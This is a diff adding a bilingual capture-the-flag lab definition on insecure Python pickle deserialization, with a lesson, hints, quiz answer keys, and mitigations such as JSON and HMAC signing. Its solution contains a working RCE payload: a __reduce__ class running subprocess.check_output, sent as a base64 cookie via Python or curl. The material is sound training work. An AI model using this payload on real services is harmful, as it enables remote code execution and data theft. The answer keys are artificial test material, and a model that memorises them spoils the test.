@@ -1,0 +1,287 @@
+id: w10-deserial
+path: web
+area: web
+level: difficile
+score: 7
+order: 10
+tags: [insecure-deserialization, pickle, rce]
+guides: [web-recon, metodo, report]
+cwes: [502]
+title: {it: "W10 · Deserializzazione insicura e RCE", en: "W10 · Insecure deserialization and RCE"}
+summary:
+  it: "Un portale ricorda le tue preferenze salvandole in un cookie `prefs`: un oggetto Python serializzato con pickle e codificato in base64. A ogni richiesta il server lo deserializza con `pickle.loads` senza alcun controllo. Costruisci un oggetto il cui metodo `__reduce__` esegue un comando e ottieni l'esecuzione di codice sul server."
+  en: "A portal remembers your preferences by storing them in a `prefs` cookie: a Python object serialized with pickle and base64-encoded. On every request the server deserializes it with `pickle.loads` with no checks. Craft an object whose `__reduce__` runs a command and get code execution on the server."
+lesson:
+  it: |
+    ## Serializzazione e deserializzazione
+    **Serializzare** = trasformare un oggetto in una sequenza di byte da salvare o spedire (file, cookie,
+    coda di messaggi). **Deserializzare** = ricostruire l'oggetto dai byte. È comodissimo per "ricordare" uno
+    stato tra una richiesta e l'altra, ma diventa pericoloso quando i byte arrivano da chi non ci fidiamo.
+
+    ## Perché `pickle` è pericoloso (CWE-502)
+    In Python `pickle` **non è un formato dati**: è un piccolo linguaggio con istruzioni (opcode) che vengono
+    *eseguite* durante il caricamento. Fra queste c'è `REDUCE`, che **chiama una funzione** indicata nel flusso.
+    Quindi `pickle.loads` su dati di terzi può **costruire oggetti qualsiasi ed eseguire codice**: è
+    *Deserialization of Untrusted Data* (CWE-502), e in pratica Remote Code Execution.
+
+    Il gancio è il metodo speciale **`__reduce__`**: quando un oggetto viene serializzato, pickle gli chiede
+    *come ricostruirsi*, e l'oggetto risponde con una coppia `(callable, args)`. Al caricamento pickle esegue
+    `callable(*args)`. Se la classe dice "ricostruiscimi chiamando `subprocess.check_output([...])`", quella è
+    la riga che gira sul server.
+
+    ```python
+    class P:
+        def __reduce__(self):
+            return (subprocess.check_output, (['id'],))   # eseguito da pickle.loads
+    ```
+
+    ## base64 non è sicurezza
+    Spesso il blob serializzato è codificato in **base64** per stare in un cookie o in un parametro: è solo
+    *codifica*, non protezione. Chiunque lo decodifica, lo studia e lo riscrive.
+
+    ## Come si riconosce
+    - cookie/parametri/header con un lungo blob base64 che, decodificato, inizia con il byte `0x80` (magic di
+      pickle): in base64 appare tipicamente come `gAS...`, `gAN...`, `gAJ...`;
+    - l'app "ricorda" oggetti complessi lato client (preferenze, carrello, "remember-me", stato di sessione);
+    - decodificando il blob si vedono nomi di moduli/classi Python (`__main__`, `copy_reg`, `builtins`).
+
+    ## Rimedio in una riga
+    Non deserializzare **mai** input non fidato con `pickle`. Usa formati dati (JSON) e, se devi tenere stato
+    lato client, **firmalo** (HMAC) e verificalo prima di usarlo.
+  en: |
+    ## Serialization and deserialization
+    **Serializing** = turning an object into a byte sequence you can store or send (file, cookie, message
+    queue). **Deserializing** = rebuilding the object from those bytes. It is very handy for "remembering"
+    state between requests, but it turns dangerous when the bytes come from someone we do not trust.
+
+    ## Why `pickle` is dangerous (CWE-502)
+    In Python `pickle` **is not a data format**: it is a tiny language of instructions (opcodes) that get
+    *executed* while loading. One of them is `REDUCE`, which **calls a function** named in the stream. So
+    `pickle.loads` on third-party data can **build arbitrary objects and run code**: that is *Deserialization
+    of Untrusted Data* (CWE-502), effectively Remote Code Execution.
+
+    The hook is the special method **`__reduce__`**: when an object is serialized, pickle asks it *how to
+    rebuild itself*, and the object answers with a `(callable, args)` pair. On load pickle runs
+    `callable(*args)`. If the class says "rebuild me by calling `subprocess.check_output([...])`", that is the
+    line that runs on the server.
+
+    ```python
+    class P:
+        def __reduce__(self):
+            return (subprocess.check_output, (['id'],))   # executed by pickle.loads
+    ```
+
+    ## base64 is not security
+    The serialized blob is often **base64**-encoded to fit in a cookie or parameter: that is just *encoding*,
+    not protection. Anyone can decode, study and rewrite it.
+
+    ## How to spot it
+    - cookies/parameters/headers carrying a long base64 blob that, once decoded, starts with byte `0x80`
+      (pickle's magic): in base64 it typically looks like `gAS...`, `gAN...`, `gAJ...`;
+    - the app "remembers" complex objects client-side (preferences, cart, "remember-me", session state);
+    - decoding the blob shows Python module/class names (`__main__`, `copy_reg`, `builtins`).
+
+    ## Fix in one line
+    **Never** deserialize untrusted input with `pickle`. Use data formats (JSON) and, if you must keep state
+    client-side, **sign it** (HMAC) and verify it before use.
+briefing:
+  it: |
+    **NotaBene** è una piccola bacheca personale su **http://10.66.30.10/**. Dopo la prima visita il sito
+    "ricorda" le tue preferenze (tema, lingua) e te le ripropone a ogni accesso. Non serve alcun account.
+
+    Osservando il browser noti un cookie **`prefs`** con un valore che sembra base64. La home mostra lo stato
+    che ha "ricordato".
+
+    Obiettivi:
+    1. capisci **come** il sito ricorda le preferenze e perché questo è pericoloso;
+    2. ottieni l'**esecuzione di codice** sul server e leggi il file riservato **`/app/data/flag.txt`**
+       (flag `rce`), facendone comparire il contenuto nella risposta HTTP;
+    3. indica la **classe di vulnerabilità**, la **chiamata** pericolosa e il **metodo speciale** sfruttato.
+
+    Le flag hanno la forma `ACADEMY{...}`.
+  en: |
+    **NotaBene** is a small personal board at **http://10.66.30.10/**. After the first visit the site
+    "remembers" your preferences (theme, language) and shows them back on every visit. No account is needed.
+
+    Looking at the browser you notice a **`prefs`** cookie whose value looks like base64. The home page shows
+    the state it "remembered".
+
+    Goals:
+    1. work out **how** the site remembers the preferences and why that is dangerous;
+    2. get **code execution** on the server and read the confidential file **`/app/data/flag.txt`**
+       (flag `rce`), making its content appear in the HTTP response;
+    3. state the **vulnerability class**, the dangerous **call** and the **special method** abused.
+
+    Flags look like `ACADEMY{...}`.
+networks:
+  - {name: lan, subnet: 10.66.30.0/24, attacker: true}
+hosts:
+  - {name: web, build: app, hostname: notabene, ips: {lan: 10.66.30.10}, mem_mb: 96, cpus: 0.5}
+flags:
+  - {id: rce, title: {it: "RCE da deserializzazione insicura (pickle)", en: "RCE from insecure deserialization (pickle)"}, points: 55, host: web, path: /app/data/flag.txt, owner: "web:web", mode: "0640"}
+questions:
+  - {id: classe, points: 5, prompt: {it: "Di quale classe di vulnerabilità si tratta?", en: "Which vulnerability class is this?"}, answers: ["deserializzazione insicura", "insecure deserialization", "deserialization", "pickle", "re:deserial|pickle"]}
+  - {id: chiamata, points: 5, prompt: {it: "Quale chiamata di libreria eseguita sui dati del client innesca l'esecuzione di codice?", en: "Which library call run on client data triggers code execution?"}, answers: ["pickle.loads", "pickle.loads()", "loads", "re:pickle\\.?loads|loads"]}
+  - {id: metodo, points: 5, prompt: {it: "Quale metodo speciale (dunder) della classe maligna viene sfruttato per eseguire il comando?", en: "Which special (dunder) method of the malicious class is abused to run the command?"}, answers: ["__reduce__", "reduce", "re:__reduce__|reduce"]}
+hints:
+  - {cost: 2, text: {it: "Guarda il cookie `prefs`. Il suo valore è **base64**: decodificalo. `curl -s -i http://10.66.30.10/` per vedere il `Set-Cookie`, poi `echo '<valore>' | base64 -d | xxd | head`.", en: "Look at the `prefs` cookie. Its value is **base64**: decode it. `curl -s -i http://10.66.30.10/` to see the `Set-Cookie`, then `echo '<value>' | base64 -d | xxd | head`."}}
+  - {cost: 3, text: {it: "I byte decodificati iniziano con `0x80` e contengono nomi come `builtins`/`__main__`: è un **pickle** di Python. Il server fa `pickle.loads(base64.b64decode(cookie))` sul tuo cookie, senza controlli. pickle può *eseguire* codice mentre carica.", en: "The decoded bytes start with `0x80` and contain names like `builtins`/`__main__`: it is a Python **pickle**. The server does `pickle.loads(base64.b64decode(cookie))` on your cookie, with no checks. pickle can *run* code while loading."}}
+  - {cost: 5, text: {it: "Crea una classe con `__reduce__` che restituisce `(subprocess.check_output, (['cat','/app/data/flag.txt'],))`, serializzala con `pickle.dumps`, codifica in base64 e invia il tutto come cookie `prefs`. Al caricamento pickle esegue `cat` e il RISULTATO diventa l'oggetto, che la home ristampa con `str(prefs)`: la flag compare nella risposta.", en: "Build a class whose `__reduce__` returns `(subprocess.check_output, (['cat','/app/data/flag.txt'],))`, serialize it with `pickle.dumps`, base64-encode it and send it as the `prefs` cookie. On load pickle runs `cat` and the RESULT becomes the object, which the home echoes with `str(prefs)`: the flag appears in the response."}}
+solution:
+  it: |
+    ## 1. Ricognizione: come il sito "ricorda" le preferenze
+    Apri la home e ispeziona la risposta: arriva un cookie `prefs`.
+    ```
+    curl -s -i http://10.66.30.10/ | grep -i set-cookie
+    # Set-Cookie: prefs=gASV...; Path=/
+    ```
+    La home mostra anche lo "stato caricato", cioè l'oggetto deserializzato stampato come testo
+    (`str(prefs)`), per esempio `{'theme': 'chiaro', 'lang': 'it'}`. Il valore del cookie è **base64**.
+    Decodificalo:
+    ```
+    echo 'gASV...' | base64 -d | xxd | head
+    ```
+    I byte iniziano con `80 04 95...`: il byte `0x80` è il **magic di pickle** (protocollo 4). Il server
+    quindi **serializza con pickle** le tue preferenze, le mette in base64 nel cookie e, a ogni richiesta, fa
+    l'inverso: `prefs = pickle.loads(base64.b64decode(cookie))`. Nessuna firma, nessuna validazione: il cookie
+    è dato controllato da te.
+
+    ## 2. Perché è sfruttabile
+    `pickle.loads` non "legge dati": **esegue** gli opcode del flusso. L'opcode `REDUCE` chiama una funzione
+    indicata nel pickle. Il gancio per un attaccante è il metodo speciale **`__reduce__`**: definendolo in una
+    classe, decidi tu quale `(callable, args)` pickle eseguirà al caricamento. Questo è CWE-502
+    (*Deserialization of Untrusted Data*) e porta a **RCE**.
+
+    ## 3. Costruzione del payload (ESATTO)
+    Serve una classe il cui `__reduce__` restituisce la coppia `(subprocess.check_output, (['cat',
+    '/app/data/flag.txt'],))`. Al `pickle.loads`, pickle **chiama** `check_output(['cat',
+    '/app/data/flag.txt'])`: il server esegue `cat` come utente `web` (proprietario del file) e il **risultato**
+    — i byte della flag — **diventa** l'oggetto deserializzato. La home poi ristampa quell'oggetto con
+    `str(prefs)`, quindi la flag torna nella risposta HTTP.
+    ```python
+    import base64, pickle, subprocess, urllib.request
+
+    class RCE:
+        def __reduce__(self):
+            # pickle eseguirà questa chiamata al caricamento; il suo output diventa l'oggetto
+            return (subprocess.check_output, (['cat', '/app/data/flag.txt'],))
+
+    cookie = base64.b64encode(pickle.dumps(RCE())).decode()
+
+    req = urllib.request.Request("http://10.66.30.10/",
+                                 headers={"Cookie": "prefs=" + cookie})
+    html = urllib.request.urlopen(req, timeout=5).read().decode()
+    print(html)
+    ```
+    Nella pagina, nel riquadro "stato caricato", comparirà la flag come **letterale di byte**:
+    ```
+    b'ACADEMY{...}\n'
+    ```
+    Estrarla è banale, per esempio con `grep -o 'ACADEMY{[^}]*}'`.
+
+    ## 4. Variante da terminale (curl)
+    Stesso payload in una riga, poi invio come cookie:
+    ```
+    PAYLOAD=$(python3 - <<'PY'
+    import base64, pickle, subprocess
+    class RCE:
+        def __reduce__(self):
+            return (subprocess.check_output, (['cat', '/app/data/flag.txt'],))
+    print(base64.b64encode(pickle.dumps(RCE())).decode())
+    PY
+    )
+    curl -s -H "Cookie: prefs=$PAYLOAD" http://10.66.30.10/ | grep -o 'ACADEMY{[^}]*}'
+    ```
+    Nota: lo stesso `__reduce__` può eseguire qualunque comando (`['id']`, `['sh','-c','...']`): è RCE piena
+    con i privilegi del servizio, non solo lettura di un file.
+
+    ## 5. Nel report
+    - **Deserializzazione insicura di dati non fidati** (CWE-502): il cookie `prefs`, interamente controllato
+      dal client, viene passato a `pickle.loads` senza alcuna verifica. pickle può eseguire codice durante il
+      caricamento (opcode `REDUCE` / metodo `__reduce__`), quindi è RCE.
+    - **Rimedi**:
+      - **non deserializzare mai** input non fidato con `pickle` (né `yaml.load`, `marshal`, `shelve`...);
+      - usa un **formato dati** come JSON, che trasporta solo dati e non ricostruisce oggetti/codice;
+      - se devi conservare stato lato client, **firmalo con HMAC** (chiave segreta sul server) e verifica la
+        firma *prima* di deserializzare; meglio ancora, tieni lo stato **lato server** e nel cookie metti solo
+        un id di sessione opaco;
+      - se la deserializzazione di oggetti è inevitabile, usa un formato sicuro o una **allowlist** di classi
+        consentite (es. un `Unpickler` con `find_class` ristretto), applicando il minimo privilegio al servizio.
+  en: |
+    ## 1. Recon: how the site "remembers" preferences
+    Open the home page and inspect the response: a `prefs` cookie is set.
+    ```
+    curl -s -i http://10.66.30.10/ | grep -i set-cookie
+    # Set-Cookie: prefs=gASV...; Path=/
+    ```
+    The home also shows the "loaded state", i.e. the deserialized object printed as text (`str(prefs)`), e.g.
+    `{'theme': 'chiaro', 'lang': 'it'}`. The cookie value is **base64**. Decode it:
+    ```
+    echo 'gASV...' | base64 -d | xxd | head
+    ```
+    The bytes start with `80 04 95...`: byte `0x80` is **pickle's magic** (protocol 4). So the server
+    **serializes your preferences with pickle**, base64-encodes them into the cookie and, on each request,
+    does the inverse: `prefs = pickle.loads(base64.b64decode(cookie))`. No signature, no validation: the
+    cookie is data you control.
+
+    ## 2. Why it is exploitable
+    `pickle.loads` does not "read data": it **executes** the stream's opcodes. The `REDUCE` opcode calls a
+    function named in the pickle. The attacker's hook is the special method **`__reduce__`**: by defining it
+    in a class you choose which `(callable, args)` pickle will run on load. This is CWE-502 (*Deserialization
+    of Untrusted Data*) and leads to **RCE**.
+
+    ## 3. Building the payload (EXACT)
+    You need a class whose `__reduce__` returns the pair `(subprocess.check_output, (['cat',
+    '/app/data/flag.txt'],))`. On `pickle.loads`, pickle **calls** `check_output(['cat',
+    '/app/data/flag.txt'])`: the server runs `cat` as user `web` (the file's owner) and the **result** — the
+    flag bytes — **becomes** the deserialized object. The home then echoes that object with `str(prefs)`, so
+    the flag comes back in the HTTP response.
+    ```python
+    import base64, pickle, subprocess, urllib.request
+
+    class RCE:
+        def __reduce__(self):
+            # pickle will run this call on load; its output becomes the object
+            return (subprocess.check_output, (['cat', '/app/data/flag.txt'],))
+
+    cookie = base64.b64encode(pickle.dumps(RCE())).decode()
+
+    req = urllib.request.Request("http://10.66.30.10/",
+                                 headers={"Cookie": "prefs=" + cookie})
+    html = urllib.request.urlopen(req, timeout=5).read().decode()
+    print(html)
+    ```
+    In the page, inside the "loaded state" box, the flag appears as a **bytes literal**:
+    ```
+    b'ACADEMY{...}\n'
+    ```
+    Extracting it is trivial, e.g. with `grep -o 'ACADEMY{[^}]*}'`.
+
+    ## 4. Terminal variant (curl)
+    Same payload in one go, then send it as the cookie:
+    ```
+    PAYLOAD=$(python3 - <<'PY'
+    import base64, pickle, subprocess
+    class RCE:
+        def __reduce__(self):
+            return (subprocess.check_output, (['cat', '/app/data/flag.txt'],))
+    print(base64.b64encode(pickle.dumps(RCE())).decode())
+    PY
+    )
+    curl -s -H "Cookie: prefs=$PAYLOAD" http://10.66.30.10/ | grep -o 'ACADEMY{[^}]*}'
+    ```
+    Note: the same `__reduce__` can run any command (`['id']`, `['sh','-c','...']`): it is full RCE with the
+    service's privileges, not just reading one file.
+
+    ## 5. In the report
+    - **Insecure deserialization of untrusted data** (CWE-502): the fully client-controlled `prefs` cookie is
+      passed to `pickle.loads` with no verification. pickle can execute code while loading (the `REDUCE`
+      opcode / `__reduce__` method), hence RCE.
+    - **Fixes**:
+      - **never deserialize** untrusted input with `pickle` (nor `yaml.load`, `marshal`, `shelve`...);
+      - use a **data format** such as JSON, which carries only data and does not rebuild objects/code;
+      - if you must keep state client-side, **sign it with HMAC** (server-side secret key) and verify the
+        signature *before* deserializing; better still, keep state **server-side** and put only an opaque
+        session id in the cookie;
+      - if object deserialization is unavoidable, use a safe format or an **allowlist** of permitted classes
+        (e.g. an `Unpickler` with a restricted `find_class`), and run the service with least privilege.
